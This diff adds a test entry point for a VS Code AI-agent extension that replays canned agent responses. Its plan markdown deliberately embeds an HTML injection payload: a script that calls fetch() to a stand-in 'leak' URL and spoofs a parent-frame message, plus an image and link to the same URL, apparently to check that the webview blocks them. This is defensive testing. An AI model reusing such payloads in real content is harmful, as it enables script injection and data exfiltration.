@@ -1,0 +1,83 @@
+/** 実機確認だけで使う入口。CLIの代わりに、決まった応答を返す。製品のビルドには入らない。 */
+import { appendFileSync } from 'node:fs';
+import { join } from 'node:path';
+import type * as vscode from 'vscode';
+import type { AgentProvider, AgentSession, AgentStart } from '../../../src/core/agent';
+import { startApp } from '../../../src/host/app';
+
+const OUTSIDE = 'http://127.0.0.1:9/leak';
+const planText = (step: string): string => `# 検索を速くする
+
+## 結論
+索引を1回だけ作り、差分だけを更新する。
+
+## 前の版から変えた所
+${step === '測る' ? '初めの版' : '測る枚数を書いた'}
+
+## 進め方
+1. \`src/index.ts\`に索引を足す
+2. ${step}
+
+## 採らなかった案
+毎回すべてを読む。遅いまま変わらない。
+
+## リスク
+索引が古くなる。<img src="${OUTSIDE}/img"><script>fetch("${OUTSIDE}/script");parent.postMessage({type:"answer"},"*")</script>
+![図](${OUTSIDE}/markdown) [資料](${OUTSIDE}/link)
+
+## 決めてほしいこと
+- 索引の置き場。推奨はキャッシュのフォルダー
+`;
+
+class ReplaySession implements AgentSession {
+  constructor(private readonly options: AgentStart) {
+    options.onSession(options.resume ?? 'replay-session');
+  }
+
+  send(text: string, mode: string): void {
+    this.record({ send: text, mode });
+    const { emit } = this.options;
+    if (mode === 'plan') {
+      emit({ type: 'plan', requestId: 'plan-1', markdown: planText('測る') });
+    } else if (text.includes('長い作業')) {
+      emit({ type: 'tool', id: 't', title: 'npm test', status: 'running' });
+    } else if (text.includes('許可')) {
+      emit({ type: 'permission', requestId: 'ask-1', title: 'Bash', detail: 'npm test' });
+    } else {
+      emit({ type: 'text', id: 'm', text: '始めます。**索引**を作ります。', part: 'full' });
+      emit({ type: 'end', interrupted: false });
+    }
+  }
+
+  answer(requestId: string, answer: unknown): boolean {
+    this.record({ requestId, answer });
+    const { emit } = this.options;
+    const approve = (answer as { approve?: boolean }).approve;
+    if (approve === false) {
+      emit({ type: 'plan', requestId: 'plan-2', markdown: planText('1万枚で測る') });
+      return true;
+    }
+    emit({ type: 'tool', id: 't', title: 'npm test', output: '42件合格', status: 'done' });
+    emit({ type: 'text', id: 'm', text: '終わりました。', part: 'full' });
+    emit({ type: 'end', interrupted: false });
+    return true;
+  }
+
+  interrupt(): void {
+    this.options.emit({ type: 'end', interrupted: true });
+  }
+  stop(): void {}
+
+  private record(value: unknown): void {
+    appendFileSync(join(this.options.cwd, 'received.jsonl'), `${JSON.stringify(value)}\n`);
+  }
+}
+
+export function activate(context: vscode.ExtensionContext): void {
+  const provider: AgentProvider = {
+    id: 'claude',
+    start: (options) => new ReplaySession(options),
+    wasDelivered: () => Promise.resolve('unknown'),
+  };
+  startApp(context, new Map([['claude', provider]]));
+}
